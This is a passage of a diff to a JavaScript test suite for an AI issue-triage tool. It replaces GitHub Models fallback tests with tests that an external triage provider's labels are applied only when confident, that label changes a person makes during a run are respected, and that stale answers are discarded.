-  const reqMeta = buildJevTriageRequest({ repo: 'littledog-inds/demo', issueNumber: 51, repoLabels: REPO_LABELS });
-
-  globalThis.fetch = async (url, opts = {}) => {
-    const method = (opts.method || 'GET').toUpperCase();
-    const u = String(url);
-    if (u === JEV_API_ENDPOINT) {
-      jevCalls += 1;
-      // Jev intentionally disagrees on type (feature) & effort (XL) so we verify shadow NEVER alters applied labels
-      return makeJsonRes(
-        makeJevAnswers({
-          type: 'type: feature',
-          areas: { 'area: tui': 0.9 },
-          impact: 1,
-          confidence: 1,
-          ease: 0,
-          areaMap: reqMeta.areaMap,
-        })
-      );
-    }
-    if (u === 'https://models.github.ai/inference/chat/completions') {
-      ghModelsCalls += 1;
-      return makeJsonRes({
-        choices: [
-          {
-            message: {
-              content: JSON.stringify({
-                type: 'type: bug',
-                areas: ['area: cli'],
-                impact: 4,
-                confidence: 4,
-                ease: 5,
-                is_p0: false,
-                summary: 'CLI crashes on empty config.',
-              }),
-            },
-          },
-        ],
-      });
-    }
-    if (method === 'GET' && u.includes('/labels')) return makeJsonRes(REPO_LABELS.map((name) => ({ name })));
-    if (method === 'GET' && u.includes('/milestones')) return makeJsonRes([{ number: 1, title: 'Backlog', state: 'open' }]);
-    if (method === 'GET' && u.includes('/comments')) return makeJsonRes([]);
-    if (method === 'GET' && u.endsWith('/issues/51')) return makeJsonRes(issue);
-    mutations.push({ method, url: u, body: opts.body ? JSON.parse(opts.body) : null });
-    return makeJsonRes({}, method === 'DELETE' ? 204 : 200);
-  };
-  console.log = (...args) => logs.push(args.join(' '));
-
-  try {
-    process.env.GITHUB_TOKEN = 'test-token';
-    process.env.TYPESAFE_API_KEY = 'ts-test-key-123456';
-    process.env.AI_TRIAGE_JEV_MODE = 'shadow';
-    process.env.REPO = 'littledog-inds/demo';
-    process.env.ISSUE_NUMBER = '51';
-    process.env.MODEL = DEFAULT_MODEL;
-    process.env.TRIGGER_MODE = 'opened';
-    process.env.REPO_DIR = os.tmpdir();
-
-    await runCli();
-
-    assert.equal(jevCalls, 1);
-    assert.equal(ghModelsCalls, 1);
-    // Labels MUST match GitHub Models, NOT Jev
-    const labelAdd = mutations.find((m) => m.method === 'POST' && m.url.endsWith('/issues/51/labels'));
-    assert.deepEqual(labelAdd?.body?.labels, ['type: bug', 'priority: P1', 'effort: S', 'area: cli']);
-
-    const shadowLine = logs.find((l) => l.startsWith('[ai-triage][jev-shadow] '));
-    assert.ok(shadowLine, 'must emit structured [ai-triage][jev-shadow] telemetry');
-    const telemetry = JSON.parse(shadowLine.slice('[ai-triage][jev-shadow] '.length));
-    assert.equal(telemetry.issueNumber, 51);
-    assert.equal(telemetry.typeMatch, false);
-    assert.equal(telemetry.areaMatch, false);
-    assert.equal(telemetry.effortMatch, false);
-    assert.equal(telemetry.priorityMatch, false);
-    assert.equal(typeof telemetry.calibratedConfidence, 'number');
-    assert.equal(typeof telemetry.latencyMs, 'number');
-    assert.equal(telemetry.jev.type, 'type: feature');
-    assert.equal(telemetry.githubModels.type, 'type: bug');
-  } finally {
-    globalThis.fetch = originalFetch;
-    console.log = originalLog;
-    for (const key of Object.keys(process.env)) {
-      if (!(key in savedEnv)) delete process.env[key];
-    }
-    Object.assign(process.env, savedEnv);
-  }
-});
-
-test('runCli Jev primary mode applies high-confidence Jev directly without calling GitHub Models, and falls back on borderline/API error/missing key', async () => {
-  const originalFetch = globalThis.fetch;
-  const savedEnv = { ...process.env };
-  const makeJsonRes = (data, status = 200) =>
-    new Response(status === 204 ? null : JSON.stringify(data), {
-      status,
-      headers: { 'Content-Type': 'application/json' },
-    });
-
-  const baseIssue = {
     number: 60,
     state: 'open',
     url: 'https://api.github.com/repos/littledog-inds/demo/issues/60',
@@ -1376,170 +1300,272 @@ test('runCli Jev primary mode applies high-confidence Jev directly without calli
     body: 'Crash during install.',
     author_association: 'OWNER',
     user: { login: 'ariel-ookla-ride' },
-    labels: [{ name: 'triage: needed' }],
+    labels: labels.map((name) => ({ name })),
     assignees: [],
     milestone: null,
   };
-  const reqMeta = buildJevTriageRequest({ repo: 'littledog-inds/demo', issueNumber: 60, repoLabels: REPO_LABELS });
 
-  const runScenario = async ({ apiKey, jevHandler }) => {
-    let jevCalls = 0;
-    let ghModelsCalls = 0;
-    const mutations = [];
-    globalThis.fetch = async (url, opts = {}) => {
-      const method = (opts.method || 'GET').toUpperCase();
-      const u = String(url);
-      if (u === JEV_API_ENDPOINT) {
-        jevCalls += 1;
-        return jevHandler(opts);
-      }
-      if (u === 'https://models.github.ai/inference/chat/completions') {
-        ghModelsCalls += 1;
-        return makeJsonRes({
-          choices: [
-            {
-              message: {
-                content: JSON.stringify({
-                  type: 'type: feature',
-                  areas: ['area: installer'],
-                  impact: 3,
-                  confidence: 3,
-                  ease: 4,
-                  is_p0: false,
-                  summary: 'Fallback GitHub Models triage.',
-                }),
-              },
-            },
-          ],
-        });
-      }
-      if (method === 'GET' && u.includes('/labels')) return makeJsonRes(REPO_LABELS.map((name) => ({ name })));
-      if (method === 'GET' && u.includes('/milestones')) {
-        return makeJsonRes([
-          { number: 1, title: 'Backlog', state: 'open' },
-          { number: 2, title: 'v2.16.0', state: 'open', due_on: '2026-12-20T00:00:00Z' },
-        ]);
-      }
-      if (method === 'GET' && u.includes('/comments')) return makeJsonRes([]);
-      if (method === 'GET' && u.endsWith('/issues/60')) return makeJsonRes(baseIssue);
-      mutations.push({ method, url: u, body: opts.body ? JSON.parse(opts.body) : null });
-      return makeJsonRes({}, method === 'DELETE' ? 204 : 200);
-    };
-
-    process.env.GITHUB_TOKEN = 'test-token';
-    process.env.TYPESAFE_API_KEY = apiKey;
-    process.env.AI_TRIAGE_JEV_MODE = 'primary';
-    process.env.REPO = 'littledog-inds/demo';
-    process.env.ISSUE_NUMBER = '60';
-    process.env.MODEL = DEFAULT_MODEL;
-    process.env.TRIGGER_MODE = 'opened';
-    process.env.REPO_DIR = os.tmpdir();
-    await runCli();
-    return { jevCalls, ghModelsCalls, mutations };
+  globalThis.fetch = async (url, opts = {}) => {
+    const method = (opts.method || 'GET').toUpperCase();
+    const u = String(url);
+    result.requests += 1;
+    assert.equal(u.includes(RETIRED_MODELS_HOST), false, 'must never call the retired GitHub Models API');
+    if (u === JEV_API_ENDPOINT) {
+      result.jevCalls += 1;
+      return jevHandler(makeJsonRes);
+    }
+    if (method === 'GET' && u.includes('/labels')) return makeJsonRes(REPO_LABELS.map((name) => ({ name })));
+    if (method === 'GET' && u.includes('/milestones')) {
+      return makeJsonRes([
+        { number: 1, title: 'Backlog', state: 'open' },
+        { number: 2, title: 'v2.16.0', state: 'open', due_on: '2026-12-20T00:00:00Z' },
+      ]);
+    }
+    if (method === 'GET' && u.includes('/comments')) return makeJsonRes([]);
+    if (method === 'GET' && u.endsWith('/issues/60')) {
+      return makeJsonRes(result.jevCalls > 0 ? { ...issue, ...later } : issue);
+    }
+    result.mutations.push({ method, url: u, body: opts.body ? JSON.parse(opts.body) : null });
+    return makeJsonRes({}, method === 'DELETE' ? 204 : 200);
   };
+  console.log = (...args) => result.logs.push(args.join(' '));
 
   try {
-    // 1. High-confidence Jev primary -> skips GitHub Models, applies labels + active release milestone for P1 bug
-    const high = await runScenario({
-      apiKey: 'ts-test-key-123456',
-      jevHandler: () =>
-        makeJsonRes(
-          makeJevAnswers({
-            type: 'type: bug',
-            typeProb: 0.95,
-            areas: { 'area: installer': 0.9 },
-            impact: 2, // ICE 3
-            confidence: 1, // ICE 2
-            ease: 1, // ICE 2 -> raw 12, bug-default floor lifts to P1!
-            isP0: 0.05,
-            areaMap: reqMeta.areaMap,
-          })
-        ),
+    Object.assign(process.env, {
+      GITHUB_TOKEN: 'test-token',
+      TYPESAFE_API_KEY: 'ts-test-key-123456',
+      TYPESAFE_KEY_PRESENT: '',
+      AI_TRIAGE_JEV_MODE: 'primary',
+      REPO: 'littledog-inds/demo',
+      ISSUE_NUMBER: '60',
+      COMMENT_ID: '',
+      TRIGGER_MODE: 'opened',
+      SWEEP_DISCOVER_ONLY: '',
+      REPO_DIR: tmpDir,
+      GITHUB_STEP_SUMMARY: summaryFile,
+      GITHUB_OUTPUT: outputFile,
+      ...env,
     });
-    assert.equal(high.jevCalls, 1);
-    assert.equal(high.ghModelsCalls, 0);
-    const highLabels = high.mutations.find((m) => m.method === 'POST' && m.url.endsWith('/issues/60/labels'));
-    assert.deepEqual(highLabels?.body?.labels, ['type: bug', 'priority: P1', 'effort: XL', 'area: installer']);
-    const highMilestone = high.mutations.find((m) => m.method === 'PATCH' && m.url.endsWith('/issues/60'));
-    assert.equal(highMilestone?.body?.milestone, 2);
-    const highComment = high.mutations.find((m) => m.method === 'POST' && m.url.endsWith('/issues/60/comments'));
-    assert.match(highComment?.body?.body || '', /TypeSafe Jev \(`jev-1\.14\.0`\)/);
-    assert.match(highComment?.body?.body || '', /— lifted by bug default\./);
-
-    // 2. Borderline Jev score (0.55) -> seamlessly falls back to GitHub Models
-    const borderline = await runScenario({
-      apiKey: 'ts-test-key-123456',
-      jevHandler: () =>
-        makeJsonRes(makeJevAnswers({ typeProb: 0.55, areaMap: reqMeta.areaMap })),
-    });
-    assert.equal(borderline.jevCalls, 1);
-    assert.equal(borderline.ghModelsCalls, 1);
-    const borderlineLabels = borderline.mutations.find((m) => m.method === 'POST' && m.url.endsWith('/issues/60/labels'));
-    assert.deepEqual(borderlineLabels?.body?.labels, ['type: feature', 'priority: P1', 'effort: M', 'area: installer']);
-
-    // 3. Jev API 503 / timeout -> fail-open fallback to GitHub Models
-    const apiErr = await runScenario({
-      apiKey: 'ts-test-key-123456',
-      jevHandler: () => makeJsonRes({ error: 'unavailable' }, 503),
-    });
-    assert.equal(apiErr.jevCalls, 1);
-    assert.equal(apiErr.ghModelsCalls, 1);
-
-    const timedOut = await runScenario({
-      apiKey: 'ts-test-key-123456',
-      jevHandler: () => Promise.reject(Object.assign(new Error('Timeout'), { name: 'TimeoutError' })),
-    });
-    assert.equal(timedOut.jevCalls, 1);
-    assert.equal(timedOut.ghModelsCalls, 1);
-
-    // 4. Missing TYPESAFE_API_KEY -> skips Jev call and uses GitHub Models
-    const noKey = await runScenario({
-      apiKey: '',
-      jevHandler: () => {
-        throw new Error('Jev must not be called without TYPESAFE_API_KEY');
-      },
-    });
-    assert.equal(noKey.jevCalls, 0);
-    assert.equal(noKey.ghModelsCalls, 1);
-
-    // 5. callJevTriage enforces redirect: 'error' and rejects oversized responses
-    await assert.rejects(
-      () =>
-        callJevTriage({
-          apiKey: 'ts-test-key-123456',
-          payload: '{}',
-          fetchImpl: async (_url, opts) => {
-            assert.equal(opts.redirect, 'error');
-            return new Response('x'.repeat(70 * 1024), { status: 200 });
-          },
-        }),
-      /exceeds size limit/
-    );
+    await runCli();
+    const read = (file) => (fs.existsSync(file) ? fs.readFileSync(file, 'utf8') : '');
+    return { ...result, summary: read(summaryFile), output: read(outputFile) };
   } finally {
     globalThis.fetch = originalFetch;
+    console.log = originalLog;
     for (const key of Object.keys(process.env)) {
       if (!(key in savedEnv)) delete process.env[key];
     }
     Object.assign(process.env, savedEnv);
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+}
+
+const JEV_AREA_MAP = buildJevTriageRequest({ repoLabels: REPO_LABELS }).areaMap;
+
+test('runCli without a provider ends green before any request, with a notice and no guess', async () => {
+  const cases = {
+    'jev_mode off': { AI_TRIAGE_JEV_MODE: 'off' },
+    'jev_mode unset': { AI_TRIAGE_JEV_MODE: '' },
+    'no key': { TYPESAFE_API_KEY: '' },
+    'no key, sweep': { TYPESAFE_API_KEY: '', TRIGGER_MODE: 'sweep', ISSUE_NUMBER: '' },
+    'key flag does not replace the key': { TYPESAFE_API_KEY: '', TYPESAFE_KEY_PRESENT: 'true' },
+  };
+  for (const [label, env] of Object.entries(cases)) {
+    const run = await runOneIssue({ env });
+    assert.equal(run.requests, 0, label);
+    assert.match(run.summary, /No automatic triage for (?:issue #60|this sweep): no model provider is set up/, label);
+    assert.match(run.summary, /Nothing was changed\. An issue with `triage: needed` keeps that label/, label);
+    assert.ok(run.logs.some((l) => l.startsWith('::notice title=AI triage::')), label);
+  }
+
+  const discover = await runOneIssue({
+    env: { TYPESAFE_API_KEY: '', TYPESAFE_KEY_PRESENT: 'false', TRIGGER_MODE: 'sweep', ISSUE_NUMBER: '', SWEEP_DISCOVER_ONLY: '1' },
+  });
+  assert.equal(discover.requests, 0);
+  assert.equal(discover.output, 'issues=[]\nhas_issues=false\n', 'no provider must not start one job per issue');
+});
+
+test('runCli primary mode applies a high-confidence answer and leaves the issue alone on anything less', async () => {
+  // Raw ICE 12, so the bug-default floor lifts to P1, which routes to the active release milestone
+  const high = await runOneIssue({
+    jevHandler: (json) =>
+      json(
+        makeJevAnswers({
+          typeProb: 0.95,
+          areas: { 'area: installer': 0.9 },
+          impact: 2,
+          confidence: 1,
+          ease: 1,
+          isP0: 0.05,
+          areaMap: JEV_AREA_MAP,
+        })
+      ),
+  });
+  assert.equal(high.jevCalls, 1);
+  const sent = (method, suffix) => high.mutations.find((m) => m.method === method && m.url.endsWith(suffix))?.body;
+  assert.deepEqual(sent('POST', '/issues/60/labels').labels, ['type: bug', 'priority: P1', 'effort: XL', 'area: installer']);
+  assert.equal(sent('PATCH', '/issues/60').milestone, 2);
+  assert.match(sent('POST', '/issues/60/comments').body, /TypeSafe Jev \(`jev-1\.14\.0`\)[\s\S]*— lifted by bug default\./);
+  assert.ok(high.mutations.some((m) => m.method === 'DELETE' && m.url.endsWith('/labels/triage%3A%20needed')));
+  assert.equal(high.summary, '');
+
+  // Somebody labels the issue as a bug while the question is out: the bug floor applies to the new label
+  const relabeled = await runOneIssue({
+    later: { labels: [{ name: 'triage: needed' }, { name: 'type: bug' }] },
+    jevHandler: (json) =>
+      json(makeJevAnswers({ type: 'type: chore', impact: 1, confidence: 1, ease: 1, areaMap: JEV_AREA_MAP })),
+  });
+  const added = relabeled.mutations.find((m) => m.method === 'POST' && m.url.endsWith('/issues/60/labels'));
+  assert.ok(added.body.labels.includes('priority: P2'), 'P3 would ignore the new bug label');
+
+  // A person sets, changes or removes a label while the question is out: that kind of label is theirs.
+  // The answer would be type: bug, priority: P1, effort: S.
+  const answer = (json) => json(makeJevAnswers({ areas: {}, areaMap: JEV_AREA_MAP }));
+  const before = ['triage: needed', 'type: chore', 'priority: P3', 'effort: XL'];
+  const races = {
+    'priority set': [['triage: needed'], ['triage: needed', 'priority: P0'], ['type: bug', 'effort: S'], []],
+    'priority changed': [before, ['triage: needed', 'type: chore', 'priority: P0', 'effort: XL'], ['type: bug', 'effort: S'], ['type: chore', 'effort: XL']],
+    'effort changed': [before, ['triage: needed', 'type: chore', 'priority: P3', 'effort: M'], ['type: bug', 'priority: P1'], ['type: chore', 'priority: P3']],
+    'type changed': [before, ['triage: needed', 'type: docs', 'priority: P3', 'effort: XL'], ['priority: P1', 'effort: S'], ['priority: P3', 'effort: XL']],
+    'priority removed': [before, ['triage: needed', 'type: chore', 'effort: XL'], ['type: bug', 'effort: S'], ['type: chore', 'effort: XL']],
+    'nothing changed': [before, before, ['type: bug', 'priority: P1', 'effort: S'], ['type: chore', 'priority: P3', 'effort: XL']],
+  };
+  for (const [label, [labels, laterLabels, added, removed]] of Object.entries(races)) {
+    const run = await runOneIssue({
+      env: { TRIGGER_MODE: 'command' },
+      labels,
+      later: { labels: laterLabels.map((name) => ({ name })) },
+      jevHandler: answer,
+    });
+    const post = run.mutations.find((m) => m.method === 'POST' && m.url.endsWith('/issues/60/labels'));
+    assert.deepEqual(post.body.labels, added, label);
+    const deleted = run.mutations.filter((m) => m.method === 'DELETE').map((m) => decodeURIComponent(m.url.split('/labels/')[1]));
+    assert.deepEqual(deleted.filter((name) => name !== 'triage: needed'), removed, label);
+    const hasPriority = laterLabels.some((name) => name.startsWith('priority: ')) || added.some((name) => name.startsWith('priority: '));
+    assert.equal(deleted.includes('triage: needed'), hasPriority, `${label}: an issue without a priority still needs a person`);
+    const comment = run.mutations.find((m) => m.method === 'POST' && m.url.endsWith('/issues/60/comments')).body.body;
+    if (label === 'priority changed') assert.match(comment, /\*\*P0\*\* \(preserved; recommended \*\*P1\*\*\)/);
+    if (label === 'priority removed') assert.match(comment, /\*\*none\*\* \(preserved; recommended \*\*P1\*\*\)/);
+  }
+  // The priority floor follows the type that stays on the issue, not the one that was proposed
+  const floors = [
+    ['type: bug', 'type: chore', 'priority: P1', 2],
+    ['type: docs', 'type: bug', 'priority: P3', 1],
+    [null, 'type: bug', 'priority: P3', 1],
+  ];
+  for (const [keptType, proposed, priority, milestone] of floors) {
+    const run = await runOneIssue({
+      env: { TRIGGER_MODE: 'command' },
+      labels: ['triage: needed', 'type: chore'],
+      later: { labels: ['triage: needed', keptType].filter(Boolean).map((name) => ({ name })) },
+      jevHandler: (json) => json(makeJevAnswers({ type: proposed, areas: {}, impact: 2, confidence: 1, ease: 1, areaMap: JEV_AREA_MAP })),
+    });
+    const post = run.mutations.find((m) => m.method === 'POST' && m.url.endsWith('/issues/60/labels'));
+    assert.deepEqual(post.body.labels, [priority, 'effort: XL'], `${keptType} stays, ${proposed} proposed`);
+    assert.equal(run.mutations.find((m) => m.method === 'PATCH' && m.url.endsWith('/issues/60')).body.milestone, milestone);
+  }
+
+  const removedInSweep = await runOneIssue({ labels: before, later: { labels: [{ name: 'triage: needed' }] }, jevHandler: answer });
+  assert.equal(removedInSweep.mutations.some((m) => m.url.endsWith('/issues/60/labels')), false, 'labels that a person removed do not come back');
+
+  // Somebody rewrites the issue while the question is out: the answer is about the old text
+  const confident = (json) => json(makeJevAnswers({ areaMap: JEV_AREA_MAP }));
+  for (const later of [{ title: 'Installer deletes the home directory' }, { body: 'It is data loss.' }, { body: null }]) {
+    for (const TRIGGER_MODE of ['opened', 'command']) {
+      const stale = await runOneIssue({ env: { TRIGGER_MODE }, jevHandler: confident, later });
+      assert.equal(stale.jevCalls, 1);
+      assert.deepEqual(stale.mutations, [], 'a stale answer must change nothing');
+      assert.match(stale.summary, /issue #60: its title or body changed while TypeSafe judged the old text/);
+    }
+  }
+
+  const quiet = {
+    'not certain enough': {
+      jevHandler: (json) => json(makeJevAnswers({ typeProb: 0.55, areaMap: JEV_AREA_MAP })),
+      summary: /not certain enough/,
+      detail: '(borderline-confidence (0.55 < 0.75)).',
+      level: 'notice',
+    },
+    'very uncertain': {
+      jevHandler: (json) => json(makeJevAnswers({ easeProb: 0.15, areaMap: JEV_AREA_MAP })),
+      summary: /not certain enough/,
+      detail: '(low-confidence (0.15)).',
+      level: 'notice',
+    },
+    'provider down': {
+      jevHandler: (json) => json({ error: 'unavailable' }, 503),
+      summary: /no usable answer/,
+      detail: '(Jev API failed (503)).',
+      level: 'warning',
+    },
+    timeout: {
+      jevHandler: () => Promise.reject(Object.assign(new Error('Timeout'), { name: 'TimeoutError' })),
+      summary: /no usable answer/,
+      detail: '(Timeout).',
+      level: 'warning',
+    },
+    'answer without the questions': {
+      jevHandler: (json) => json({ answers: {} }),
+      summary: /no usable answer/,
+      detail: '(Invalid Jev choice answer for "type").',
+      level: 'warning',
+    },
+    'shadow mode': {
+      env: { AI_TRIAGE_JEV_MODE: 'shadow' },
+      jevHandler: (json) => json(makeJevAnswers({ areaMap: JEV_AREA_MAP })),
+      summary: /shadow mode only logs what TypeSafe would set/,
+      detail: '',
+      level: 'notice',
+    },
+  };
+  for (const [label, { env, jevHandler, summary, detail, level }] of Object.entries(quiet)) {
+    const run = await runOneIssue({ env, jevHandler });
+    assert.equal(run.jevCalls, 1, label);
+    assert.deepEqual(run.mutations, [], `${label}: the issue must stay as it was`);
+    assert.match(run.summary, summary, label);
+    assert.match(run.summary, /No automatic triage for issue #60: /, label);
+    if (detail) assert.equal(run.summary.includes(detail), false, `${label}: provider text stays out of the summary file`);
+    assert.ok(run.logs.some((l) => l.startsWith(`::${level} title=AI triage::`) && l.endsWith(detail)), label);
+    if (label === 'shadow mode') {
+      const line = run.logs.find((l) => l.startsWith('[ai-triage][jev-shadow] '));
+      const proposal = JSON.parse(line.slice('[ai-triage][jev-shadow] '.length));
+      assert.equal(proposal.accepted, true);
+      assert.equal(proposal.type, 'type: bug');
+    }
   }
 });
 
-test('compareTriageResults reports agreement ratios accurately', () => {
-  const telemetry = compareTriageResults(
-    {
-      triage: { type: 'type: bug', areas: ['area: cli', 'area: tui'], effort: 'effort: S', priority: 'priority: P1', ice: 80 },
-      calibratedConfidence: 0.88,
-      accepted: true,
-      rejectionReason: null,
-    },
-    { type: 'type: bug', areas: ['area: tui', 'area: cli'], effort: 'effort: S', priority: 'priority: P1', ice: 80 },
-    { issueNumber: 77, jevLatencyMs: 310, ghLatencyMs: 1450 }
+test('callJevTriage refuses redirects and oversized responses', async () => {
+  await assert.rejects(
+    () =>
+      callJevTriage({
+        apiKey: 'ts-test-key-123456',
+        payload: '{}',
+        fetchImpl: async (_url, opts) => {
+          assert.equal(opts.redirect, 'error');
+          return new Response('x'.repeat(70 * 1024), { status: 200 });
+        },
+      }),
+    /exceeds size limit/
   );
-  assert.equal(telemetry.typeMatch, true);
-  assert.equal(telemetry.areaMatch, true);
-  assert.equal(telemetry.areaJaccard, 1);
-  assert.equal(telemetry.effortMatch, true);
-  assert.equal(telemetry.priorityMatch, true);
-  assert.equal(telemetry.allCoreMatch, true);
-  assert.equal(telemetry.latencyMs, 310);
+});
+
+test('nothing in AI triage and the acceptance gate still reaches for GitHub Models', () => {
+  const root = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..');
+  const files = [
+    'scripts/ai-triage.mjs',
+    'scripts/pr-lifecycle-ac.mjs',
+    'scripts/bootstrap-repo.sh',
+    'scripts/bootstrap-repo.ps1',
+    '.github/workflows/ai-triage-reusable.yml',
+    '.github/workflows/pr-ac-gate-reusable.yml',
+  ];
+  for (const name of files) {
+    const text = fs.readFileSync(path.join(root, name), 'utf8');
+    assert.doesNotMatch(text, /models\.github\.ai|\bmodels: read|openai\//, name);
+  }
+  const triage = fs.readFileSync(path.join(root, '.github/workflows/ai-triage-reusable.yml'), 'utf8');
+  const discover = triage.slice(triage.indexOf('  sweep_discover:'), triage.indexOf('  sweep_triage:'));
+  assert.match(discover, /TYPESAFE_KEY_PRESENT: \$\{\{ secrets\.typesafe_api_key != '' \}\}/);
+  assert.doesNotMatch(discover, /TYPESAFE_API_KEY:/, 'the discovery job must not receive the key');
 });
